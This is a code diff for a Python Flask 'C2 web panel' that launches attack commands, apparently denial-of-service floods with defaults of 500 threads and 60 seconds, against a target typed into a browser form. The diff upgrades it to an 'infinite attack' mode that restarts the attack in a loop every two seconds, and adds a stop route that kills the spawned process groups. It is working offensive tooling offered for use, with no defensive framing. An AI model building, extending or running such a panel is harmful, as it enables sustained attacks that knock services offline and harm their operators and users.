@@ -1,13 +1,17 @@
 ##############################
-# DCFBD C2 Web Panel v2.2    #
-# Py3.8+ & GitBash Compatible#
+# DCFBD C2 Web Panel v2.3    #
+# Infinite Attack & Fixes    #
 ##############################
 
-import os, sys, time, webbrowser, subprocess, threading
+import os, sys, time, webbrowser, subprocess, threading, signal
 from queue import Queue
 from flask import Flask, render_template_string, request, jsonify, Response
 
 app = Flask(__name__)
+
+# ---------- STATE ----------
+attack_running = False
+current_process = None
 
 # ---------- LOG SYSTEM ----------
 log_queue = Queue()
@@ -15,10 +19,10 @@ log_queue = Queue()
 def log(msg, level="info"):
     ts = time.strftime("%H:%M:%S")
     color = {
-        "info": "#e0e0e0",   # Light grey
-        "success": "#ffcc00", # Yellow
-        "error": "#ff3333",   # Red
-        "warn": "#ff8800",    # Orange
+        "info": "#e0e0e0",   
+        "success": "#ffcc00", 
+        "error": "#ff3333",   
+        "warn": "#ff8800",    
     }.get(level, "#e0e0e0")
     
     entry = f'<div style="margin-bottom: 4px;"><span style="color:{color}">[{ts}]</span> {msg}</div>'
@@ -30,7 +34,7 @@ def log_stream():
         try:
             msg = log_queue.get(timeout=30)
         except:
-            yield "data: \n\n"   # heartbeat
+            yield "data: \n\n"   
             continue
         yield f"data: {msg}\n\n"
 
@@ -44,7 +48,6 @@ def build_command(method, args):
     target = target.replace(";", "").replace("|", "").replace("&", "")
     type_arg = type_arg.replace(";", "").replace("|", "").replace("&", "")
 
-    # Defaults for internal commands
     t = "60"
     threads = "500"
     
@@ -87,29 +90,44 @@ def build_command(method, args):
 
     return None
 
-# ---------- RUNNER ----------
+# ---------- RUNNER (LOOP) ----------
 def run_attack(method, args, cmd):
-    log(f"Starting {method.upper()} on {args.get('target')}", "warn")
-    for single in cmd:
-        log(f"CMD: {single}", "info")
-        try:
-            # shell=True is required for go/perl/node commands to work natively
-            proc = subprocess.Popen(single, shell=True,
-                                    stdout=subprocess.PIPE,
-                                    stderr=subprocess.STDOUT,
-                                    text=True, bufsize=1)
-            count = 0
-            for line in proc.stdout:
-                if line.strip():
-                    log(f"  {line.strip()}", "info")
-                count += 1
-                if count > 50: # limit output to prevent browser crash
-                    proc.terminate()
-                    break
-            proc.wait()
-            log(f"Finished {method.upper()}", "success")
-        except Exception as e:
-            log(f"Error: {e}", "error")
+    global attack_running, current_process
+    log(f"Started INFINITE attack on {args.get('target')}", "warn")
+    
+    while attack_running:
+        for single in cmd:
+            if not attack_running:
+                break
+                
+            log(f"Executing: {single}", "info")
+            try:
+                # Start process as new group to kill all children later
+                current_process = subprocess.Popen(single, shell=True,
+                                        stdout=subprocess.PIPE,
+                                        stderr=subprocess.STDOUT,
+                                        text=True, bufsize=1,
+                                        preexec_fn=os.setsid if os.name != 'nt' else None)
+                count = 0
+                for line in current_process.stdout:
+                    if not attack_running:
+                        break
+                    if line.strip():
+                        log(f"  {line.strip()}", "info")
+                    count += 1
+                    if count > 50: # Prevent browser crash from too many logs
+                        break
+                
+                # Wait for process to finish
+                current_process.wait()
+                
+            except Exception as e:
+                log(f"Error: {e}", "error")
+                time.sleep(2)
+
+        if attack_running:
+            log("Attack cycle finished. Restarting in 2 seconds...", "warn")
+            time.sleep(2) # Wait 2s before starting again
 
 # ---------- WEB UI ----------
 HTML = r"""
@@ -212,31 +230,43 @@ HTML = r"""
     box-shadow: 0 0 10px rgba(255, 51, 51, 0.3);
   }
 
+  .btn-group {
+    display: flex;
+    gap: 10px;
+  }
+
   button {
-    width: 100%;
+    flex: 1;
     padding: 15px;
-    background: linear-gradient(135deg, #990000, #ff3333);
     color: #ffffff;
     border: 1px solid rgba(255, 255, 255, 0.1);
     font-weight: bold;
     font-size: 15px;
-    letter-spacing: 2px;
+    letter-spacing: 1px;
     border-radius: 8px;
     cursor: pointer;
     transition: all 0.2s ease;
     text-transform: uppercase;
+  }
+
+  #btn-start {
+    background: linear-gradient(135deg, #990000, #ff3333);
     box-shadow: 0 4px 15px rgba(255, 51, 51, 0.3);
   }
 
-  button:hover {
-    background: linear-gradient(135deg, #ff3333, #ff5555);
-    box-shadow: 0 4px 20px rgba(255, 51, 51, 0.5);
+  #btn-start:hover { background: linear-gradient(135deg, #ff3333, #ff5555); }
+
+  #btn-stop {
+    background: linear-gradient(135deg, #333333, #555555);
+    box-shadow: 0 4px 15px rgba(0, 0, 0, 0.5);
+    display: none;
   }
+  
+  #btn-stop:hover { background: linear-gradient(135deg, #555555, #777777); }
 
   button:disabled {
-    background: #333;
-    color: #666;
-    cursor: wait;
+    opacity: 0.5;
+    cursor: not-allowed;
     box-shadow: none;
   }
 
@@ -309,7 +339,10 @@ HTML = r"""
     <label>Type (Method / Port)</label>
     <input id="type" placeholder="GET / POST / 80 / 443" value="GET" />
 
-    <button class="start" id="btn" onclick="startAttack()">START ATTACK</button>
+    <div class="btn-group">
+      <button id="btn-start" onclick="startAttack()">START ATTACK</button>
+      <button id="btn-stop" onclick="stopAttack()">STOP ATTACK</button>
+    </div>
   </div>
 
   <div class="glass-panel">
@@ -321,7 +354,8 @@ HTML = r"""
 
 <script>
 const logBox = document.getElementById('logs');
-const btn    = document.getElementById('btn');
+const btnStart = document.getElementById('btn-start');
+const btnStop = document.getElementById('btn-stop');
 
 const es = new EventSource('/stream');
 es.onmessage = (e) => {
@@ -342,8 +376,9 @@ function startAttack() {
     return;
   }
 
-  btn.disabled = true;
-  btn.textContent = 'RUNNING...';
+  btnStart.disabled = true;
+  btnStart.textContent = 'RUNNING...';
+  btnStop.style.display = 'block';
   
   fetch('/attack', {
     method: 'POST',
@@ -353,12 +388,16 @@ function startAttack() {
   .then(r => r.json())
   .then(d => {
     if (!d.ok) alert('Error: ' + d.error);
-  })
-  .finally(() => {
-    setTimeout(() => {
-      btn.disabled = false;
-      btn.textContent = 'START ATTACK';
-    }, 1500);
+  });
+}
+
+function stopAttack() {
+  fetch('/stop', { method: 'POST' })
+  .then(r => r.json())
+  .then(d => {
+    btnStart.disabled = false;
+    btnStart.textContent = 'START ATTACK';
+    btnStop.style.display = 'none';
   });
 }
 </script>
@@ -374,29 +413,53 @@ def index():
 @app.route("/stream")
 def stream():
     return Response(log_stream(), mimetype="text/event-stream",
-                    headers={"Cache-Control": "no-cache",
-                             "X-Accel-Buffering": "no"})
+                    headers={"Cache-Control": "no-cache", "X-Accel-Buffering": "no"})
 
 @app.route("/attack", methods=["POST"])
 def attack():
+    global attack_running
     data = request.get_json() or {}
     method = data.get("method", "").lower()
     
     if not method:
         return jsonify(ok=False, error="No method selected")
+        
+    if attack_running:
+         return jsonify(ok=False, error="Attack is already running!")
 
     cmd = build_command(method, data)
     if not cmd:
         return jsonify(ok=False, error=f"Unknown method: {method}")
 
+    attack_running = True
     threading.Thread(target=run_attack, args=(method, data, cmd), daemon=True).start()
     return jsonify(ok=True, cmd=cmd)
+
+@app.route("/stop", methods=["POST"])
+def stop():
+    global attack_running, current_process
+    attack_running = False
+    log("Stopping attack...", "warn")
+    
+    if current_process:
+        try:
+            # Kill process group to ensure Go/Node/Python scripts die
+            if os.name == 'nt':
+                subprocess.call(['taskkill', '/F', '/T', '/PID', str(current_process.pid)])
+            else:
+                os.killpg(os.getpgid(current_process.pid), signal.SIGTERM)
+        except Exception as e:
+            log(f"Error killing process: {e}", "error")
+            
+    current_process = None
+    log("Attack stopped.", "error")
+    return jsonify(ok=True)
 
 # ---------- MAIN ----------
 def main():
     print("""
     =========================================
-       DCFBD C2 WEB PANEL (Minimal UI)
+       DCFBD C2 WEB PANEL (Infinite Mode)
     =========================================
     """)
     print("  [*] Starting local server...")
@@ -406,7 +469,6 @@ def main():
     print("  [*] Opening in browser...\n")
     threading.Timer(1.2, lambda: webbrowser.open(url)).start()
     
-    # use_reloader=False is required for Git Bash to prevent it from opening twice
     app.run(host="127.0.0.1", port=5000, debug=False, threaded=True, use_reloader=False)
 
 if __name__ == "__main__":
